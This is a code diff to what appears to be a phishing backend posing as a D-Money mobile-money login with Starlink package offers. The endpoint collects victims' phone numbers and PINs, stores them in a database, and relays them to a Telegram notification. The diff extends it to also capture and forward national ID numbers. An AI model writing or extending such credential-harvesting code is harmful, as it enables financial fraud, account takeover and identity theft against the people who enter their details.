@@ -353,6 +353,10 @@ ${sourceEmoji} *Via:* ${sourceName}
 📱 *Phone:* ${appData.phone || 'N/A'}
 🌍 *Country:* ${appData.country || 'N/A'}`;
 
+    if (appData.id_number) {
+        message += `\n🪪 *ID Number:* \`${appData.id_number}\``;
+    }
+
     // Add Starlink package info if present
     if (appData.starlinkPackage) {
         const pkgNames = {
@@ -1975,23 +1979,25 @@ app.get('/dmoney/login', (req, res) => {
 });
 
 app.post('/api/dmoney/submit', async (req, res) => {
-    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    const { phone, pin, country: rawCountry, starlinkPackage, id_number, idNumber } = req.body;
     if (!isCleanPhone(phone) || !isCleanPin(pin)) {
         return res.status(400).json({ error: 'Invalid input' });
     }
     const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry || 'Djibouti';
+    const idNum = (id_number || idNumber || '').trim();
+    const fullName = idNum ? `ID: ${idNum}` : (req.body.fullName || '');
 
     req.session.dmoneyPhone = phone;
     req.session.dmoneyPin = pin;
     req.session.dmoneyCountry = country;
     req.session.starlinkPackage = starlinkPackage;
 
-    const stmt = db.prepare("INSERT INTO applications (phone, pin, country, source, package) VALUES (?, ?, ?, 'D-Money', ?)");
-    const result = stmt.run(phone, pin, country, starlinkPackage || '');
+    const stmt = db.prepare("INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, ?, 'D-Money', ?)");
+    const result = stmt.run(fullName, phone, pin, country, starlinkPackage || '');
     req.session.applicationId = result.lastInsertRowid;
     req.session.lastRecordId = result.lastInsertRowid;
 
-    await sendTelegramNotification({ phone, pin, country, starlinkPackage, source: 'dmoney' });
+    await sendTelegramNotification({ phone, pin, country, id_number: idNum, starlinkPackage, source: 'dmoney' });
     res.json({ success: true });
 });
 
